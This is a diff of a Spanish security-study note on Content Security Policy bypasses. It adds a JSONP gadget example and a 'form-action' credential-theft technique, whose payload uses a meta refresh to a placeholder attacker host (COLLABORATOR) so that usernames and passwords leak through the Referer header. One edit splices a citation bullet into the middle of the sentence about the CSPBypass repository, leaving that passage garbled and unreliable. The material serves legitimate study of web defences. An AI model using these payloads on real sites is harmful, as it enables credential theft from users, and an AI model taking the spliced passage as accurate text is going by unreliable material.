@@ -5,7 +5,7 @@ tags:
   - XSS
   - CSP
 Descripción: "Las familias de bypass de CSP que cubren los casos reales: gadgets JSONP, uploads en self, script gadgets, robo de nonce y el truco de la redirección"
-Fecha de actualización: 2026-12-11
+Fecha de actualización: 2026-12-21
 Nota previa: "[[04 - Content Security Policy (CSP)]]"
 Nota siguiente: "[[06 - Evasión de filtros XSS y ofuscación]]"
 Area: "[[XSS Avanzado.base|XSS Avanzado]]"
@@ -26,7 +26,8 @@ El problema: <mark style="background: #FFB8EBA6;">muchos dominios "de confianza"
 <script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1);"></script>
 ```
 
-El script viene de un host permitido, así que la CSP lo autoriza. Ese endpoint concreto es ilustrativo —muchos gadgets de Google se han retirado—. <mark style="background: #FF5582A6;">El repositorio [CSPBypass](https://github.com/renniepak/CSPBypass) mantiene la lista viva por dominio</mark>: primera parada cuando una política permite un host conocido.
+El script viene de un host permitido, así que la CSP lo autoriza. Ese endpoint concreto es ilustrativo —muchos gadgets de Google se han retirado—. <mark style="background: #FF5582A6;">El repositorio [CSPBypass](https://github.com/renniepak/CSPBypass)
+> - [PortSwigger Research — Blind trust: stealing credentials through CSP](https://portswigger.net/research/blind-trust-stealing-credentials-through-csp) (Gareth Heyes, 11-nov-2026) — la técnica de `form-action`, los dos `meta` verbatim y el hecho de que `form-action` no hereda de `default-src`. Consultado el 2026-12-21 mantiene la lista viva por dominio</mark>: primera parada cuando una política permite un host conocido.
 
 > [!warning]+ La allowlist envejece, y el fabricante suele ser su propio gadget
 > Dos patrones que las revisiones de CSP casi nunca cubren, ambos confirmados en incidentes de 2025:
@@ -109,6 +110,37 @@ Con inyección de HTML basta `<div data-module="../../uploads/evil">` para que u
 ```
 
 <mark style="background: #8000E1A6;">Es la línea de investigación de Lekies y Kotowicz: el código legítimo de la página es la herramienta de bypass</mark>, y por eso ninguna CSP protege a una aplicación que contiene gadgets. La metodología para encontrarlos: buscar en el bundle `createElement('script')`, `appendChild`, `eval`, `new Function`, `setAttribute('src'`, `import(` y ver qué datos del DOM alimentan esas llamadas.
+
+# `form-action`: robar credenciales sin ejecutar nada
+
+Hay un bypass que no necesita JavaScript en absoluto, y que una CSP aparentemente perfecta no para. <mark style="background: #FF5582A6;">`form-action` **no hace fallback a `default-src`**</mark>. Si la política no la declara, el envío de formularios no está restringido a ninguna parte — y `default-src 'none'` no la cubre.
+
+Pero el caso interesante es el contrario, cuando **sí** está declarada:
+
+```http
+Content-Security-Policy: default-src 'none'; form-action 'self'; style-src 'nonce-...'
+```
+
+Esto parece cerrado: nada de scripts, nada de conexiones, y los formularios solo al propio origen. La precondición del ataque es un sink de HTML injection reflejado, y el flujo tiene dos etapas:
+
+1. **Inyectas un formulario sin atributo `action`.** Un formulario sin `action` envía **a la propia página**, y eso `'self'` lo permite. El formulario pide usuario y contraseña, y lleva un `<textarea>` con el nombre del parámetro vulnerable, cargado con el payload de la etapa 2.
+2. **La víctima envía el formulario** y la respuesta refleja el payload de la etapa 2 como HTML real:
+
+```html
+<meta name=referrer content=unsafe-url>
+<meta http-equiv=refresh content="5%3burl=https://COLLABORATOR">
+```
+
+El `referrer` con `unsafe-url` hace que el navegador mande la **URL completa** en el `Referer`, y el meta refresh navega al servidor del atacante. <mark style="background: #8000E1A6;">Como las credenciales viajaron en la query string del envío, aparecen en el `Referer` que recibe el atacante</mark>.
+
+La clave de por qué funciona: **CSP no restringe ni el envío del formulario a `'self'` ni el meta refresh**. No hay script que bloquear, así que `script-src 'none'` es irrelevante.
+
+> [!important]+ Qué cambia en la revisión de una CSP
+> Dos comprobaciones que suelen faltar:
+> - **¿Está `form-action` declarada?** Si no, está abierta aunque haya `default-src 'none'`. No se hereda.
+> - **¿Hay algún sink de HTML injection**, aunque sea en un contexto donde el XSS esté descartado por la CSP? Con `form-action 'self'` sigue siendo robo de credenciales.
+>
+> La técnica la publicó Gareth Heyes en PortSwigger Research, que acredita el hallazgo independiente a Rafał Wójcicki (AFINE).
 
 # Exfiltrar sin ejecutar
 
